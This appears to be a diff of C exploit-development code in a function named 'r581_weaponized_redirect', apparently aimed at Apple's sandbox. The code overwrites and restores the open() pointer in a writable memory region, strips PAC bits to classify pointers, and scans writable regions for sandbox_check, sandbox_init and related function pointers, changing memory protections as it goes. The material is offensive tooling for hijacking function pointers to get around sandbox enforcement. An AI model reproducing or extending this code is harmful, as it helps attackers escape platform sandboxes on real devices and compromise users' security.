@@ -42518,30 +42518,40 @@ void r581_weaponized_redirect(void) {
             /* Restore open */
             *(uint64_t *)(r6_addr + 0x3260) = orig_open;
 
-            /* Phase 3: What calls through these slots? Dump full table */
-            rlog("\n--- Phase 3: Full region 6 symbol table dump ---\n");
-            int sym_count = 0;
+            /* Phase 3: Quick region 6 stats (no slow dladdr) */
+            rlog("\n--- Phase 3: Region 6 pointer stats ---\n");
+            int code_ptrs = 0, data_ptrs = 0;
             for (mach_vm_size_t off = 0; off + 8 <= r6_size && off < 0x8000; off += 8) {
                 uint64_t val = *(uint64_t *)(r6_addr + off);
-                if (val >= (uintptr_t)cache_base && val < (uintptr_t)cache_base + cache_len) {
-                    Dl_info dli;
-                    if (dladdr((void *)(uintptr_t)val, &dli) && dli.dli_sname) {
-                        if (sym_count < 50) {
-                            rlog("  0x%04llx: %s\n", (unsigned long long)off, dli.dli_sname);
-                        }
-                        sym_count++;
-                    }
+                uint64_t stripped = val & 0x0000FFFFFFFFFFFFULL;
+                if (stripped >= (uintptr_t)cache_base && stripped < (uintptr_t)cache_base + cache_len) {
+                    code_ptrs++;
+                } else if (stripped > 0x100000000ULL && stripped < 0x800000000000ULL) {
+                    data_ptrs++;
                 }
             }
-            rlog("Total symbols in region 6: %d\n", sym_count);
+            rlog("Region 6: %d code pointers, %d data pointers in first 32KB\n", code_ptrs, data_ptrs);
 
-            /* Phase 4: Scan for sandbox_check in ALL regions */
-            rlog("\n--- Phase 4: Exhaustive sandbox_check search ---\n");
+            /* Phase 4: Exact sandbox function pointer search */
+            rlog("\n--- Phase 4: Sandbox function search (exact match) ---\n");
             void *sb_check = dlsym(RTLD_DEFAULT, "sandbox_check");
-            uintptr_t sb_addr = (uintptr_t)sb_check;
-            rlog("sandbox_check address: 0x%llx\n", (unsigned long long)sb_addr);
+            void *sb_init = dlsym(RTLD_DEFAULT, "sandbox_init");
+            void *sb_ext = dlsym(RTLD_DEFAULT, "sandbox_extension_consume");
+            void *sb_free = dlsym(RTLD_DEFAULT, "sandbox_free_error");
+            uintptr_t sb_targets[] = {
+                (uintptr_t)sb_check, (uintptr_t)sb_init,
+                (uintptr_t)sb_ext, (uintptr_t)sb_free
+            };
+            const char *sb_names[] = {
+                "sandbox_check", "sandbox_init",
+                "sandbox_extension_consume", "sandbox_free_error"
+            };
+            for (int s = 0; s < 4; s++) {
+                rlog("%s: 0x%llx\n", sb_names[s],
+                     (unsigned long long)sb_targets[s]);
+            }
 
-            /* Also search for pointers NEAR sandbox_check (within same page) */
+            int sb_found = 0;
             for (int r = 0; r < n_writable; r++) {
                 mach_vm_address_t ra = writable_regions[r];
                 mach_vm_size_t rs = writable_sizes[r];
@@ -42559,19 +42569,14 @@ void r581_weaponized_redirect(void) {
                     for (mach_vm_size_t off = page_off; off + 8 <= page_end; off += 8) {
                         uint64_t val = *(volatile uint64_t *)(ra + off);
                         uint64_t stripped = val & 0x0000FFFFFFFFFFFFULL;
-
-                        if (val == sb_addr || stripped == sb_addr) {
-                            rlog("  EXACT: region %d + 0x%llx = 0x%llx\n",
-                                 r, (unsigned long long)off, (unsigned long long)val);
-                        }
-                        if ((stripped & ~0xFFFULL) == (sb_addr & ~0xFFFULL) && stripped != sb_addr) {
-                            Dl_info dli;
-                            if (dladdr((void *)(uintptr_t)stripped, &dli) && dli.dli_sname) {
-                                if (strstr(dli.dli_sname, "sandbox")) {
-                                    rlog("  NEAR: region %d + 0x%llx = 0x%llx -> %s\n",
-                                         r, (unsigned long long)off, (unsigned long long)val,
-                                         dli.dli_sname);
-                                }
+                        for (int s = 0; s < 4; s++) {
+                            if (!sb_targets[s]) continue;
+                            if (val == sb_targets[s] || stripped == sb_targets[s]) {
+                                rlog("  *** %s at region %d + 0x%llx (val=0x%llx %s) ***\n",
+                                     sb_names[s], r, (unsigned long long)off,
+                                     (unsigned long long)val,
+                                     val != sb_targets[s] ? "PAC" : "UNSIGNED");
+                                sb_found++;
                             }
                         }
                     }
@@ -42579,6 +42584,7 @@ void r581_weaponized_redirect(void) {
 
                 mach_vm_protect(mach_task_self(), ra, rs, FALSE, VM_PROT_READ);
             }
+            rlog("Total sandbox function pointers found: %d\n", sb_found);
 
             mach_vm_protect(mach_task_self(), r6_addr, r6_size, FALSE, VM_PROT_READ);
         }
